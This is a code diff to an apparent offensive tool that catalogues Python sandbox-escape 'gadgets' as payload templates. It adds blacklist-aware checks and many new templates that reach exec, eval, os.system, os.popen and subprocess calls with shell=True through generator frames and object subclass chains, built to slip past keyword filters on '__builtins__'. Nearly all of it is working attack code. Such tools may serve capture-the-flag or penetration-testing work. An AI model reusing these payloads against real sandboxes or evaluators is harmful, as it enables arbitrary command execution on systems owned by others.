@@ -9,6 +9,10 @@ export const executeGadgets: Gadget[] = [
     requires: {},
     template: 'exec({userCode})',
     priority: 0,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
     variants: [
       'exec({userCode})',
       "exec('{userCode}')",
@@ -21,6 +25,10 @@ export const executeGadgets: Gadget[] = [
     requires: {},
     template: 'eval({userCode})',
     priority: 1,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_compile_exec',
@@ -29,6 +37,10 @@ export const executeGadgets: Gadget[] = [
     requires: {},
     template: "compile({userCode}, '', 'exec')",
     priority: 3,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_breakpoint',
@@ -37,6 +49,10 @@ export const executeGadgets: Gadget[] = [
     requires: {},
     template: 'breakpoint()',
     priority: 4,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
 
   // === Execution via __builtins__ ===
@@ -47,6 +63,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}['exec']({userCode})",
     priority: 0,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_builtins_eval',
@@ -55,6 +75,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}['eval']({userCode})",
     priority: 0,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_builtins_exec_dict',
@@ -63,6 +87,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}.__dict__['exec']({userCode})",
     priority: 1,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_builtins_eval_dict',
@@ -71,6 +99,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}.__dict__['eval']({userCode})",
     priority: 1,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_builtins_exec_module',
@@ -79,6 +111,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: '{builtins}.exec({userCode})',
     priority: 0,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_builtins_eval_module',
@@ -87,6 +123,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: '{builtins}.eval({userCode})',
     priority: 1,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
 
   // === Execution via os module ===
@@ -121,6 +161,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}['__import__']('os').system({userCode})",
     priority: 2,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
 
   // === Execution via subprocess module ===
@@ -163,6 +207,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}['__import__']('subprocess').call({userCode}, shell=True)",
     priority: 2,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
 
   // === Execution via subclass chain directly ===
@@ -223,6 +271,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}['__import__']('os').popen({userCode}).read()",
     priority: 2,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_one_liner_subprocess_run',
@@ -231,6 +283,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}['__import__']('subprocess').run({userCode}, shell=True)",
     priority: 2,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_one_liner_subprocess_popen',
@@ -239,6 +295,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}['__import__']('subprocess').Popen({userCode}, shell=True).communicate()",
     priority: 3,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_one_liner_subprocess_check_output',
@@ -247,6 +307,10 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}['__import__']('subprocess').check_output({userCode}, shell=True)",
     priority: 2,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_one_liner_os_execl',
@@ -255,5 +319,171 @@ export const executeGadgets: Gadget[] = [
     requires: { builtins: 'builtins' },
     template: "{builtins}['__import__']('os').execl('/bin/sh', 'sh', '-c', {userCode})",
     priority: 3,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+
+  // === Self-contained no-builtins gadgets (no deps required) ===
+  {
+    id: 'execute_gen_frame_exec',
+    description: '(a for a in ()).gi_frame.f_builtins[\'exec\']({userCode}) — generator frame builtins recovery to exec',
+    produces: 'execute',
+    requires: {},
+    template: "(a for a in ()).gi_frame.f_builtins['exec']({userCode})",
+    priority: 5,
+  },
+  {
+    id: 'execute_gen_frame_eval',
+    description: '(a for a in ()).gi_frame.f_builtins[\'eval\']({userCode}) — generator frame builtins to eval',
+    produces: 'execute',
+    requires: {},
+    template: "(a for a in ()).gi_frame.f_builtins['eval']({userCode})",
+    priority: 5,
+  },
+  {
+    id: 'execute_gen_frame_import_os_system',
+    description: '(a for a in ()).gi_frame.f_builtins[\'__import__\'](\'os\').system({userCode}) — gen frame builtins, import os, system',
+    produces: 'execute',
+    requires: {},
+    template: "(a for a in ()).gi_frame.f_builtins['__import__']('os').system({userCode})",
+    priority: 6,
+  },
+  {
+    id: 'execute_gen_frame_import_subprocess_call',
+    description: '(a for a in ()).gi_frame.f_builtins[\'__import__\'](\'subprocess\').call({userCode}, shell=True) — gen frame builtins, import subprocess, call',
+    produces: 'execute',
+    requires: {},
+    template: "(a for a in ()).gi_frame.f_builtins['__import__']('subprocess').call({userCode}, shell=True)",
+    priority: 6,
+  },
+  {
+    id: 'execute_self_list_subclass_exec',
+    description: '[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'exec\']({userCode}) — list subclass chain to exec',
+    produces: 'execute',
+    requires: {},
+    template: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['exec']({userCode})",
+    priority: 8,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+  {
+    id: 'execute_self_dict_subclass_exec',
+    description: '{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'exec\']({userCode}) — dict subclass chain to exec',
+    produces: 'execute',
+    requires: {},
+    template: "{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['exec']({userCode})",
+    priority: 9,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+  {
+    id: 'execute_self_str_subclass_exec',
+    description: '\'\'.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'exec\']({userCode}) — string subclass chain to exec',
+    produces: 'execute',
+    requires: {},
+    template: "''.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['exec']({userCode})",
+    priority: 8,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+  {
+    id: 'execute_self_list_subclass_os_system',
+    description: '[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'__import__\'](\'os\').system({userCode}) — list subclass to os.system',
+    produces: 'execute',
+    requires: {},
+    template: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').system({userCode})",
+    priority: 10,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+  {
+    id: 'execute_self_str_subclass_os_system',
+    description: '\'\'.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'__import__\'](\'os\').system({userCode}) — string subclass to os.system',
+    produces: 'execute',
+    requires: {},
+    template: "''.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').system({userCode})",
+    priority: 10,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+  {
+    id: 'execute_subclass_os_system_direct_133',
+    description: '{base}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'system\']({userCode}) — subclass direct to os.system, bypasses __builtins__',
+    produces: 'execute',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['system']({userCode})",
+    priority: 6,
+  },
+  {
+    id: 'execute_subclass_os_system_direct_142',
+    description: '{base}.__class__.__bases__[0].__subclasses__()[142].__init__.__globals__[\'system\']({userCode}) — subclass direct to os.system, bypasses __builtins__ (index 142)',
+    produces: 'execute',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[142].__init__.__globals__['system']({userCode})",
+    priority: 6,
+  },
+  {
+    id: 'execute_subclass_os_system_direct_158',
+    description: '{base}.__class__.__bases__[0].__subclasses__()[158].__init__.__globals__[\'system\']({userCode}) — subclass direct to os.system, bypasses __builtins__ (index 158, Python 3.11+)',
+    produces: 'execute',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[158].__init__.__globals__['system']({userCode})",
+    priority: 6,
+    minPython: '3.11',
+  },
+  {
+    id: 'execute_subclass_os_system_direct_160',
+    description: '{base}.__class__.__bases__[0].__subclasses__()[160].__init__.__globals__[\'system\']({userCode}) — subclass direct to os.system, bypasses __builtins__ (index 160, Python 3.11+)',
+    produces: 'execute',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[160].__init__.__globals__['system']({userCode})",
+    priority: 6,
+    minPython: '3.11',
+  },
+  {
+    id: 'execute_subclass_os_popen_direct_133',
+    description: '{base}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'popen\']({userCode}).read() — subclass direct to os.popen, bypasses __builtins__',
+    produces: 'execute',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['popen']({userCode}).read()",
+    priority: 7,
+  },
+  {
+    id: 'execute_subclass_os_popen_direct_142',
+    description: '{base}.__class__.__bases__[0].__subclasses__()[142].__init__.__globals__[\'popen\']({userCode}).read() — subclass direct to os.popen, bypasses __builtins__ (index 142)',
+    produces: 'execute',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[142].__init__.__globals__['popen']({userCode}).read()",
+    priority: 7,
+  },
+  {
+    id: 'execute_subclass_os_popen_direct_158',
+    description: '{base}.__class__.__bases__[0].__subclasses__()[158].__init__.__globals__[\'popen\']({userCode}).read() — subclass direct to os.popen, bypasses __builtins__ (index 158, Python 3.11+)',
+    produces: 'execute',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[158].__init__.__globals__['popen']({userCode}).read()",
+    priority: 7,
+    minPython: '3.11',
+  },
+  {
+    id: 'execute_subclass_os_popen_direct_160',
+    description: '{base}.__class__.__bases__[0].__subclasses__()[160].__init__.__globals__[\'popen\']({userCode}).read() — subclass direct to os.popen, bypasses __builtins__ (index 160, Python 3.11+)',
+    produces: 'execute',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[160].__init__.__globals__['popen']({userCode}).read()",
+    priority: 7,
+    minPython: '3.11',
   },
 ];
